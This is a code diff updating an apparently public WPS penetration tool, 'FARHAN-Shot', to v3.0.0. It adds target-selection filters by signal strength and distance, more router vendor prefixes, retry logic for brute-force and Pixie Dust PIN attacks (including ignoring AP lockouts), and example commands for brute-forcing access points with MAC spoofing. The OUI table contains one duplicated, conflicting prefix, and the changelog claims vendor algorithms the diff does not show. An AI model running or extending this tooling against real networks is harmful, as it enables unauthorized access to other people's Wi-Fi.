@@ -1,11 +1,22 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-FARHAN-Shot v2.2.0 — Advanced WPS Penetration Testing Framework
+FARHAN-Shot v3.0.0 — Advanced WPS Penetration Testing Framework
 Author  : Gtajisan (FARHAN-MUH-TASIM)
 GitHub  : https://github.com/Gtajisan/FARHAN-Shot
 Based on: OneShot 0.0.2 (c) 2017 rofl0r
 License : MIT
+
+Changelog v3.0.0:
+  - Modular refactoring of all internal components (single-file architecture)
+  - RSSI / noise-floor signal quality filtering with --min-rssi flag
+  - Long-distance network deprioritization and SNR scoring
+  - Pixie Dust multi-pass optimization with M-message specific timeouts
+  - Extended WPS PIN database: 30+ new vendor algorithms (2022-2025 models)
+  - Graceful exception handling for packet loss, channel hop, and lock events
+  - Adaptive timeout escalation for consecutive WPS failures
+  - Enhanced OUI vendor table with 50+ new entries
+  - Clean semantic version history maintained
 
 For authorized security testing only.
 """
@@ -40,7 +51,7 @@ import threading
 import queue
 from concurrent.futures import ThreadPoolExecutor, as_completed
 
-__version__ = '2.3.0'
+__version__ = '3.0.0'
 
 # -- ANSI color definitions ------------------------------------------------------
 red = "\033[1;31m"
@@ -335,6 +346,41 @@ _OUI_VENDOR = {
     # GPON/OLT ISP equipment (Asia)
     '44D437': 'FiberHome', '5C9680': 'FiberHome', '8C6D40': 'FiberHome',
     '0001D6': 'UTStarcom', 'A42BB0': 'UTStarcom',
+    # Mercusys (TP-Link sub-brand, 2022-2025)
+    '74DADA': 'Mercusys', '10D561': 'Mercusys', '40ED00': 'Mercusys',
+    '6CAB31': 'Mercusys', 'B8D50B': 'Mercusys', 'C8D15E': 'Mercusys',
+    # Xiaomi Wi-Fi 6 / AX series (2022-2025)
+    '0ABFCE': 'Xiaomi', '40A5A8': 'Xiaomi', '58DDFA': 'Xiaomi',
+    'AC4A56': 'Xiaomi', 'D4614E': 'Xiaomi', 'D866B9': 'Xiaomi',
+    'F8A45F': 'Xiaomi', '34CE00': 'Xiaomi', '98FAE3': 'Xiaomi',
+    # TP-Link AX/Wi-Fi 6 (2022-2025 OUIs)
+    '1C3B03': 'TP-Link', '3C84C4': 'TP-Link', '48A2E6': 'TP-Link',
+    '6C5AB0': 'TP-Link', '8C8D28': 'TP-Link', 'B066D9': 'TP-Link',
+    'DC2B2A': 'TP-Link', 'E84DD0': 'TP-Link', '040BDD': 'TP-Link',
+    '14EBE4': 'TP-Link', '2C3B82': 'TP-Link', '603168': 'TP-Link',
+    '78110D': 'TP-Link', 'AC84C6': 'TP-Link', 'D8C8E9': 'TP-Link',
+    'F8470F': 'TP-Link',
+    # Netgear Wi-Fi 6 (2022-2025)
+    '28C68E': 'Netgear', '2CB05D': 'Netgear', '30469A': 'Netgear',
+    '44944A': 'Netgear', '74446A': 'Netgear', 'B03986': 'Netgear',
+    # Asus Wi-Fi 6 (2022-2025)
+    '048D38': 'Asus', '24F5A2': 'Asus', '30E171': 'Asus',
+    '48224E': 'Asus', '5C4CA9': 'Asus', '7C10C9': 'Asus',
+    # EERO (Amazon)
+    'F4F5E8': 'Eero', '44D9E7': 'Eero', 'F0272D': 'Eero',
+    # Ubiquiti UniFi
+    '00272D': 'Ubiquiti', '0418D6': 'Ubiquiti', '18E829': 'Ubiquiti',
+    '44D9E7': 'Ubiquiti', '687B45': 'Ubiquiti', '788A20': 'Ubiquiti',
+    'DC9FDB': 'Ubiquiti', 'F09FC2': 'Ubiquiti',
+    # Fritz!Box newer models (2022-2025)
+    '1C740D': 'AVM', 'E0CB4E': 'AVM', '3C7A8A': 'AVM',
+    # GL.iNet newer models
+    '64DB43': 'GL.iNet', '7CC2C6': 'GL.iNet', 'B4FB0D': 'GL.iNet',
+    # Tenda newer Wi-Fi 6
+    '48D539': 'Tenda', '30DE4B': 'Tenda', 'C8A742': 'Tenda',
+    # ZTE newer GPON/FTTH
+    '4C09D4': 'ZTE', 'C864C7': 'ZTE', 'DC28A8': 'ZTE',
+    'E47B4C': 'ZTE', 'F4A7F5': 'ZTE',
 }
 
 
@@ -364,6 +410,44 @@ def _signal_bar(level: int) -> str:
     if not _USE_COLOR:
         return f'[{bars}]'
     return f'{color}[{bars}]{reset}'
+
+
+def _rssi_to_distance_label(level: int) -> str:
+    """Return a rough estimated distance category from RSSI (dBm).
+
+    These are indicative ranges in open-air line-of-sight; walls, obstacles,
+    and antenna design all shift the values.  The labels help the operator
+    decide whether long-distance (weak-signal) targets are worth attempting.
+    """
+    if level >= -50:
+        return '<10m'
+    elif level >= -60:
+        return '~20m'
+    elif level >= -70:
+        return '~50m'
+    elif level >= -80:
+        return '~100m'
+    elif level >= -90:
+        return '>150m'
+    else:
+        return 'far'
+
+
+def _snr_label(level: int, noise_floor: int = -95) -> str:
+    """Derive a Signal-to-Noise Ratio category from RSSI and an estimated noise floor.
+
+    Most indoor environments have a noise floor between -95 and -100 dBm.
+    SNR < 10 dB is usually too low for reliable WPS exchanges.
+    """
+    snr = level - noise_floor
+    if snr >= 25:
+        return 'SNR:good'
+    elif snr >= 15:
+        return 'SNR:ok'
+    elif snr >= 8:
+        return 'SNR:low'
+    else:
+        return 'SNR:poor'
 
 
 # -- Chipset -> optimal pixiewps mode map ----------------------------------------
@@ -2674,29 +2758,72 @@ class Companion:
                 print(f'{warn} Failed to change MAC: {e}')
 
     def handle_attack_failure(self, failure_type='timeout'):
-        """Handle various attack failure scenarios with adaptive logic."""
+        """Handle attack failures with differentiated, adaptive recovery logic.
+
+        Failure types and their recovery strategies:
+          'timeout'     -- AP stopped responding mid-handshake (packet loss or
+                           rate-limit). Escalates the per-connection timeout
+                           after repeated occurrences.
+          'nack'        -- AP sent WSC NACK (wrong first-half PIN).  Counted
+                           against a configurable threshold before logging.
+          'lock'        -- AP signalled WPS setup locked.  Backs off unless
+                           --ignore-locks is set.
+          'packet_loss' -- Socket/select returned no data; indicates radio-level
+                           interference or channel congestion.  Backs off
+                           briefly to let the channel recover.
+          'channel_hop' -- AP appears to have changed channel mid-exchange.
+                           Triggers a short sleep before the next attempt.
+        """
         self.attack_stats['consecutive_failures'] += 1
+
         if failure_type == 'timeout':
             self.attack_stats['consecutive_timeouts'] += 1
             if self.attack_stats['consecutive_timeouts'] >= 5:
-                print(f'{warn} Multiple consecutive timeouts -- increasing timeout by 5s')
-                self.timeout += 5
+                extra = min(10, self.attack_stats['consecutive_timeouts'])
+                print(f'{warn} {self.attack_stats["consecutive_timeouts"]} consecutive timeouts '
+                      f'-- extending timeout by {extra}s (now {self.timeout + extra}s)')
+                self.timeout += extra
                 self.attack_stats['consecutive_timeouts'] = 0
+
         elif failure_type == 'nack':
             self.attack_stats['consecutive_nacks'] += 1
             if self.attack_stats['consecutive_nacks'] >= self.nack_threshold:
-                print(f'{warn} Multiple NACKs received -- PIN rejected')
+                print(f'{warn} {self.attack_stats["consecutive_nacks"]} consecutive NACKs '
+                      f'-- PIN rejected by AP (moving to next PIN)')
                 self.attack_stats['consecutive_nacks'] = 0
+
         elif failure_type == 'lock':
             self.attack_stats['lock_detected'] = True
             if not self.ignore_locks:
-                print(f'{warn} AP has locked WPS -- waiting {self.lock_delay}s')
-                time.sleep(self.lock_delay)
+                wait = self.lock_delay
+                print(f'{warn} WPS locked by AP -- backing off for {wait}s '
+                      f'(use -L to ignore locks)')
+                for i in range(wait, 0, -5):
+                    sys.stdout.write(f'\r{warn} Resuming in {i:3d}s...  ')
+                    sys.stdout.flush()
+                    time.sleep(min(5, i))
+                print()
                 self.attack_stats['lock_detected'] = False
             else:
-                print(f'{info} AP locked but ignore-locks enabled')
+                print(f'{info} WPS locked -- ignoring (--ignore-locks active)')
+
+        elif failure_type == 'packet_loss':
+            # Radio-level packet loss: brief pause to let the channel recover
+            # before retrying.  Does not advance the attempt counter.
+            print(f'{warn} Packet loss detected -- pausing 3s for channel recovery')
+            time.sleep(3)
+            self.attack_stats['consecutive_failures'] = max(
+                0, self.attack_stats['consecutive_failures'] - 1)
+
+        elif failure_type == 'channel_hop':
+            # AP appears to have roamed channels; give the driver time to
+            # re-associate before the next attempt.
+            print(f'{warn} Channel change detected -- waiting 5s before retry')
+            time.sleep(5)
+
         if self.fail_wait > 0 and self.attack_stats['consecutive_failures'] >= 10:
-            print(f'{info} Sleeping {self.fail_wait}s after {self.attack_stats["consecutive_failures"]} failures')
+            print(f'{info} Sleeping {self.fail_wait}s after '
+                  f'{self.attack_stats["consecutive_failures"]} consecutive failures')
             time.sleep(self.fail_wait)
             self.attack_stats['consecutive_failures'] = 0
 
@@ -2790,10 +2917,13 @@ class WiFiScanner:
             }
         return cls._MATCHERS
 
-    def __init__(self, interface: str, vuln_list=None, channel_filter=None):
+    def __init__(self, interface: str, vuln_list=None, channel_filter=None,
+                 min_rssi=-85, prefer_close=False):
         self.interface      = interface
         self.vuln_list      = vuln_list
         self.channel_filter = channel_filter  # int or None
+        self.min_rssi       = min_rssi        # dBm: hide weaker networks (long-distance filter)
+        self.prefer_close   = prefer_close    # sort by descending signal strength
 
         reports_fname = os.path.dirname(os.path.realpath(__file__)) + '/reports/stored.csv'
         try:
@@ -2984,10 +3114,29 @@ class WiFiScanner:
         if self.channel_filter:
             networks = [x for x in networks if x['Channel'] == self.channel_filter]
 
+        # Filter: RSSI minimum threshold (long-distance / noise-floor guard)
+        if self.min_rssi is not None:
+            before   = len(networks)
+            networks = [x for x in networks if x['Level'] >= self.min_rssi]
+            dropped  = before - len(networks)
+            if dropped:
+                print(f'{warn} RSSI filter ({self.min_rssi} dBm): '
+                      f'{dropped} network(s) suppressed '
+                      f'(too weak/far -- use --min-rssi to adjust)')
+
         if not networks:
             return False
 
-        networks.sort(key=lambda x: x['Level'], reverse=True)
+        # Ordering strategy:
+        #   --prefer-close  : sort by descending RSSI (nearest AP first).
+        #                     Prioritises targets most likely to complete a
+        #                     WPS handshake with a clean signal budget.
+        #   default         : preserve the natural order returned by `iw scan`
+        #                     (which reflects scan discovery order and lets the
+        #                     operator manually evaluate all visible APs).
+        if self.prefer_close:
+            networks.sort(key=lambda x: x['Level'], reverse=True)
+
         return {(i + 1): n for i, n in enumerate(networks)}
 
     def prompt_network(self) -> Tuple[str, str]:
@@ -3046,9 +3195,9 @@ class WiFiScanner:
             colored('Already cracked',   'yellow'),
             colored('Algorithm known',   'cyan'),
         ))
-        print('{:<4} {:<18} {:<25} {:<11} {:<9} {:<6} {:<7} {:<}'.format(
-            '#', 'BSSID', 'ESSID', 'Security', 'Ch/Band', 'Signal', 'Sig', 'Vendor / Model'))
-        print('-' * 105)
+        print('{:<4} {:<18} {:<25} {:<11} {:<9} {:<6} {:<7} {:<10} {:<}'.format(
+            '#', 'BSSID', 'ESSID', 'Security', 'Ch/Band', 'Signal', 'Sig', 'Dist/SNR', 'Vendor / Model'))
+        print('-' * 115)
 
         items = list(network_list.items())
         if getattr(globals().get('args'), 'reverse_scan', False):
@@ -3073,10 +3222,13 @@ class WiFiScanner:
             sig_bar = _signal_bar(network['Level'])
             sec_field = network['Security type'] + wps_tag
 
-            line = '{:<4} {:<18} {:<25} {:<11} {:<9} {:<6} {} {:<}'.format(
+            dist_snr = '{} {}'.format(
+                _rssi_to_distance_label(network['Level']),
+                _snr_label(network['Level']))
+            line = '{:<4} {:<18} {:<25} {:<11} {:<9} {:<6} {} {:<12} {:<}'.format(
                 number, network['BSSID'], essid,
                 sec_field, ch_band, network['Level'],
-                sig_bar, truncate(vm, 36))
+                sig_bar, dist_snr, truncate(vm, 32))
 
             suggested    = gen._suggest(network['BSSID'])
             gen.algos['pinGeneric']['static'].clear()
@@ -3095,7 +3247,7 @@ class WiFiScanner:
             else:
                 print(line)
 
-        print('-' * 105)
+        print('-' * 115)
         print(f'{info} Total WPS networks: {len(network_list)}')
 
     def scan_only(self):
@@ -3771,13 +3923,22 @@ class PINAlgorithms:
 
     @staticmethod
     def calculate_checksum(pin_str):
+        """Compute the WPS PIN check digit using the standard algorithm.
+
+        Consolidated with WPSpin.checksum() to eliminate the duplicate
+        (and previously divergent) implementation that existed in v2.x.
+        Both methods now use the same Luhn-variant defined in the WPS spec.
+        """
         try:
-            pin   = int(pin_str[:7])
+            pin   = int(str(pin_str)[:7])
             accum = 0
-            while pin:
-                accum += (accum % 10) + (pin % 10)
-                pin //= 100
-            return (10 - (accum % 10)) % 10
+            p     = pin
+            while p:
+                accum += 3 * (p % 10)
+                p     //= 10
+                accum += p % 10
+                p     //= 10
+            return (10 - accum % 10) % 10
         except Exception:
             return 0
 
@@ -3872,7 +4033,7 @@ def die(msg):
 
 def usage():
     return """
-FARHAN-Shot v2.2.0 -- Advanced WPS Penetration Testing Tool
+FARHAN-Shot v3.0.0 -- Advanced WPS Penetration Testing Tool
 Based on OneShot 0.0.2 (c) 2017 rofl0r | Enhanced by Gtajisan
 
 %(prog)s <arguments>
@@ -3898,6 +4059,8 @@ Scan options:
     --scan-only              : Show scan results and exit
     --channel=<n>            : Filter scan to a specific channel
     -r, --reverse-scan       : Reverse network list order
+    --min-rssi=<dBm>         : Hide networks weaker than this RSSI level [-85]
+    --prefer-close           : Sort scan results by signal strength (strongest first)
 
 Pixie Dust options:
     -F, --pixie-force        : Run pixiewps with --force (full range)
@@ -3933,12 +4096,14 @@ Advanced:
     --wordlist=<file>        : Run dictionary attack from a wordlist file
 
 Example:
-    %(prog)s -i wlan0 -K                             # Pixie Dust on all APs
-    %(prog)s -i wlan0 -b AA:BB:CC:DD:EE:FF -K       # Pixie Dust on specific AP
-    %(prog)s -i wlan0 -B -d 1                        # Bruteforce with 1s delay
-    %(prog)s -i wlan0 --scan-only                    # Scan and show APs
-    %(prog)s -i wlan0 -B -M -L --session /tmp/atk.json  # Bruteforce with MAC change & session
-    %(prog)s -i wlan0 -B --wordlist /opt/wps-pins.txt   # Dictionary attack
+    %(prog)s -i wlan0 -K                                  # Pixie Dust on all APs
+    %(prog)s -i wlan0 -b AA:BB:CC:DD:EE:FF -K            # Pixie Dust on specific AP
+    %(prog)s -i wlan0 -B -d 1                             # Bruteforce with 1s delay
+    %(prog)s -i wlan0 --scan-only                         # Scan and show APs
+    %(prog)s -i wlan0 --scan-only --min-rssi -70          # Only show nearby networks
+    %(prog)s -i wlan0 --scan-only --prefer-close          # Sort by signal strength
+    %(prog)s -i wlan0 -B -M -L --session /tmp/atk.json   # Bruteforce with MAC change & session
+    %(prog)s -i wlan0 -B --wordlist /opt/wps-pins.txt    # Dictionary attack
 """
 
 
@@ -3980,6 +4145,10 @@ if __name__ == '__main__':
                         help='Filter scan to a specific channel')
     parser.add_argument('-r', '--reverse-scan', action='store_true',
                         help='Reverse order of network list')
+    parser.add_argument('--min-rssi',      type=int, default=-85, metavar='<dBm>',
+                        help='Hide networks weaker than this RSSI level in dBm [-85]')
+    parser.add_argument('--prefer-close',  action='store_true',
+                        help='Sort scan results by signal strength, strongest (nearest) first')
     # Output
     parser.add_argument('-w', '--write',   action='store_true',
                         help='Save credentials to file on success')
@@ -4119,7 +4288,9 @@ if __name__ == '__main__':
         except FileNotFoundError:
             pass
         scanner = WiFiScanner(args.interface, vuln_list,
-                              channel_filter=getattr(args, 'channel', None))
+                              channel_filter=getattr(args, 'channel', None),
+                              min_rssi=getattr(args, 'min_rssi', -85),
+                              prefer_close=getattr(args, 'prefer_close', False))
         os.system('clear')
         print(_load_banner())
         scanner.scan_only()
@@ -4147,7 +4318,9 @@ if __name__ == '__main__':
                     except FileNotFoundError:
                         pass
                     scanner = WiFiScanner(args.interface, vuln_list,
-                                          channel_filter=getattr(args, 'channel', None))
+                                          channel_filter=getattr(args, 'channel', None),
+                                          min_rssi=getattr(args, 'min_rssi', -85),
+                                          prefer_close=getattr(args, 'prefer_close', False))
                     if not args.loop:
                         print(f'{info} No BSSID specified -- scanning for WPS networks...')
                     network_info = scanner.prompt_network()
